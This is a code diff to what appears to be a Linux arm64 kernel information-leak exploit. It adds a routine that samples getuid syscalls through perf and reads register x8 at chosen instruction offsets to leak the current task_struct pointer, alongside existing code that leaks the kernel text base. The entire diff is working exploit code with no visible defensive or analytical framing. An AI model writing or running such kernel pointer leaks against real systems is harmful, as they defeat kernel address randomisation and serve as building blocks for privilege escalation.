@@ -139,6 +139,8 @@ static int collect_self(struct prec *out, int max, int mode)
 
     if (mode == 0) {
         for (long i = 0; i < 400000L; i++) syscall(SYS_getppid);
+    } else if (mode == 4) {
+        for (long i = 0; i < 600000L; i++) syscall(SYS_getuid);
     } else if (mode == 5) {
         int fw = 0;
         for (long i = 0; i < 250000L; i++)
@@ -464,6 +466,46 @@ static int leak_current_cs(uint64_t g_text, uint64_t *g_cur)
     return 1;
 }
 
+/* Direct current leak from __arm64_sys_getuid:
+ *   +0x00 mrs x8, sp_el0
+ *   +0x04 adrp x9,...
+ *   +0x08 ldr x8,[x8,#0x7e8]
+ * A sample with IP at +0x04 or +0x08 therefore carries task_struct* in x8.
+ * Do not accept +0x00 (perf may report the sampled IP itself there). */
+static int leak_current_getuid(uint64_t g_text, uint64_t *g_cur)
+{
+    enum { N = 300000 };
+    struct prec *rs = calloc(N, sizeof(*rs));
+    uint64_t vals[128]; int cnt[128]; int nv = 0;
+    int i, k, n, best = 0, window = 0;
+    uint64_t bv = 0, lo = g_text + 0x5bb88ULL;
+    if (!rs) return 0;
+    n = collect_self(rs, N, 4);
+    if (n < 0) { free(rs); return 0; }
+    for (i = 0; i < n; i++) {
+        uint64_t off = rs[i].ip - lo, v;
+        if (off > 0x18) continue;
+        window++;
+        if (off != 4 && off != 8) continue;
+        v = rs[i].x8;
+        if (!is_task_ptr(v, g_text)) continue;
+        for (k = 0; k < nv; k++) if (vals[k] == v) break;
+        if (k == nv) { if (nv >= 128) continue; vals[nv] = v; cnt[nv] = 0; nv++; }
+        cnt[k]++;
+        if (cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
+    }
+    free(rs);
+    printf("[getuid-leak] n=%d getuid_window=%d candidates=%d best=%d\n",
+           n, window, nv, best);
+    for (k = 0; k < nv && k < 8; k++)
+        printf("[getuid-candidate] 0x%llx hits=%d\n", (unsigned long long)vals[k], cnt[k]);
+    if (!bv || best < 2) return 0;
+    *g_cur = bv;
+    printf("[+] munch current(getuid x8)=0x%llx hits=%d\n",
+           (unsigned long long)bv, best);
+    return 1;
+}
+
 /* ------------------------------------------------------------------------- */
 /* Optional diagnostic: this thread's VMAP stack 16 KiB block, majority vote. */
 /* Leak-only; not needed to compute slide/current.                           */
@@ -555,6 +597,10 @@ int main(int argc, char **argv)
         !leak_current_cs(g_text, &g_cur)) rc = 3;
     if (argc > 1 && !strcmp(argv[1], "stack")) leak_own_stack();
     if (argc > 1 && !strcmp(argv[1], "depth")) depth_probe(g_text);
+    if (argc > 1 && !strcmp(argv[1], "getuid")) {
+        uint64_t g2 = 0;
+        if (leak_current_getuid(g_text, &g2)) printf("[+] getuid method accepted 0x%llx\n", (unsigned long long)g2);
+    }
 out:
     printf("=== leak-only result rc=%d text=%s current=%s ===\n", rc,
            g_text ? "leaked" : "not-leaked", g_cur ? "leaked" : "not-leaked");
